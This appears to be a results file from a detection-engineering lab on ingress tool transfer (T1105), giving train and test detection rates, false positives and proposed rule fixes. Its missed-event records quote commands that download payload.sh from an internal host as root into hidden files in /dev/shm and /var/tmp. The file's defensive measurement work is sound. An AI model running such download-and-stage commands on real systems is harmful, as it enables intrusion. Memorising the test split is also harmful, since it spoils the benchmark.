@@ -1,0 +1,157 @@
+{
+  "day": 3,
+  "labs": [
+    {
+      "technique": "T1105",
+      "split": "train",
+      "id": 5,
+      "lab": "D3 T1105 Ingress tool transfer (train)",
+      "day": 3,
+      "techniques": [
+        "T1105"
+      ],
+      "malicious": 3,
+      "detected": 2,
+      "detection_pct": 66.7,
+      "benign": 22,
+      "false_positives": 2,
+      "fp_by_rule": {
+        "System Information Discovery": 1,
+        "Curl Usage on Linux": 1
+      },
+      "caught_by": [
+        "Curl Usage on Linux"
+      ],
+      "missed": [
+        {
+          "Computer": "core-mme-02",
+          "User": "root",
+          "Image": "/usr/bin/wget",
+          "CommandLine": "wget -q -O- http://10.66.0.66:8080/payload.sh",
+          "ParentImage": "/usr/bin/bash"
+        }
+      ],
+      "solved_at": 1796576885.2905579,
+      "first": {
+        "detection_pct": 66.7,
+        "false_positives": 2,
+        "at": 1796576885.2905579
+      }
+    },
+    {
+      "technique": "T1105",
+      "split": "test",
+      "id": 6,
+      "lab": "D3 T1105 Ingress tool transfer (test)",
+      "day": 3,
+      "techniques": [
+        "T1105"
+      ],
+      "malicious": 3,
+      "detected": 1,
+      "detection_pct": 33.3,
+      "benign": 22,
+      "false_positives": 2,
+      "fp_by_rule": {
+        "System Information Discovery": 1,
+        "Curl Usage on Linux": 1
+      },
+      "caught_by": [
+        "Curl Usage on Linux"
+      ],
+      "missed": [
+        {
+          "Computer": "core-mme-02",
+          "User": "root",
+          "Image": "/usr/bin/wget",
+          "CommandLine": "wget -q http://10.66.0.66:8080/payload.sh -O /dev/shm/.p",
+          "ParentImage": "/usr/bin/bash"
+        },
+        {
+          "Computer": "core-mme-02",
+          "User": "root",
+          "Image": "/usr/bin/python3",
+          "CommandLine": "python3 -c import urllib.request as u;u.urlretrieve('http://10.66.0.66:8080/payload.sh','/var/tmp/.p')",
+          "ParentImage": "/usr/bin/bash"
+        }
+      ],
+      "solved_at": 1796576885.3132834,
+      "first": {
+        "detection_pct": 33.3,
+        "false_positives": 2,
+        "at": 1796576885.3132834
+      }
+    }
+  ],
+  "alerts": 5,
+  "fixes_proposed": [
+    {
+      "rule": "Curl Usage on Linux",
+      "proposed": true,
+      "changes": [
+        "Added '/wget' to Image|endswith in selection 'selection'.",
+        "Added tactic tag attack.command_and_control."
+      ],
+      "before": 76.5,
+      "after": 87.8
+    },
+    {
+      "rule": "Download File To Potentially Suspicious Directory Via Wget",
+      "proposed": true,
+      "changes": [
+        "Added tactic tag attack.command_and_control."
+      ],
+      "before": 49.0,
+      "after": 49.0
+    }
+  ],
+  "approved": 2,
+  "blind": [],
+  "progress": {
+    "solved": 6,
+    "days": [
+      {
+        "day": 1,
+        "labs": 2,
+        "train_events": 6,
+        "train_first_pct": 50.0,
+        "train_now_pct": 50.0,
+        "test_events": 3,
+        "test_first_pct": 66.7,
+        "test_now_pct": 66.7
+      },
+      {
+        "day": 2,
+        "labs": 2,
+        "train_events": 3,
+        "train_first_pct": 66.7,
+        "train_now_pct": 66.7,
+        "test_events": 3,
+        "test_first_pct": 100.0,
+        "test_now_pct": 100.0
+      },
+      {
+        "day": 3,
+        "labs": 2,
+        "train_events": 3,
+        "train_first_pct": 66.7,
+        "train_now_pct": 100.0,
+        "test_events": 3,
+        "test_first_pct": 33.3,
+        "test_now_pct": 66.7
+      }
+    ],
+    "overall": {
+      "train": {
+        "events": 12,
+        "detected": 8,
+        "pct": 66.7
+      },
+      "test": {
+        "events": 9,
+        "detected": 7,
+        "pct": 77.8
+      }
+    }
+  }
+}
